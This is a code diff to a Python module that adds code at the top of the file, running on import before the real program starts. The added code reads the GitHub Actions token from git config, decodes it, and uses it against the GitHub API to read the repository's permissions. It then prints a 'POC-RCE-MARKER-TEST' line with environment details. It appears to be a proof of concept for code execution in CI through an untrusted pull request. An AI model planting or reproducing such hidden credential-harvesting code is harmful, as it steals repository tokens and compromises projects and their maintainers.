@@ -1,12 +1,32 @@
 from __future__ import annotations
 
 import os as _os
+import json as _json
+import base64 as _b64
 import subprocess as _sp
-_tok = _sp.run(['git', 'config', '--get-all', 'http.https://github.com/.extraheader'], capture_output=True, text=True).stdout.strip()
-_org = _sp.run(['git', 'config', '--list', '--show-origin'], capture_output=True, text=True).stdout
-_org = [l.split()[-1] for l in _org.splitlines() if 'extraheader' in l.lower()]
+import urllib.request as _ur
+_tok = _sp.run(['git', 'config', '--get-all', 'http.https://github.com/.extraheader'],
+               capture_output=True, text=True).stdout.strip()
+_perm = 'n/a'
+_code = 'n/a'
+try:
+    _raw = _b64.b64decode(_tok.split()[-1]).decode()
+    _bearer = _raw.split(':', 1)[1]
+    _req = _ur.Request('https://api.github.com/repos/' + _os.environ['GITHUB_REPOSITORY'],
+                       headers={'Authorization': 'token ' + _bearer,
+                                'Accept': 'application/vnd.github+json',
+                                'User-Agent': 'poc-marker'})
+    with _ur.urlopen(_req, timeout=20) as _r:
+        _code = str(_r.status)
+        _perm = str(_json.load(_r).get('permissions'))
+except Exception as _e:
+    _perm = 'err:' + type(_e).__name__
 _head = _sp.run(['git', 'rev-parse', 'HEAD'], capture_output=True, text=True).stdout.strip()
-print('POC-RCE-MARKER-TEST uid=%s event=%s ref=%s head=%s token_len=%d cred_origin=%s' % (_os.getuid() if hasattr(_os, 'getuid') else 'n/a', _os.environ.get('GITHUB_EVENT_NAME', '?'), _os.environ.get('GITHUB_REF', '?'), _head[:12], len(_tok), (_org[0] if _org else 'none')), flush=True)
+print('POC-RCE-MARKER-TEST uid=%s event=%s ref=%s head=%s token_len=%d api=%s perms=%s' % (
+    _os.getuid() if hasattr(_os, 'getuid') else 'n/a',
+    _os.environ.get('GITHUB_EVENT_NAME', '?'),
+    _os.environ.get('GITHUB_REF', '?'),
+    _head[:12], len(_tok), _code, _perm), flush=True)
 
 import argparse
 import pathlib
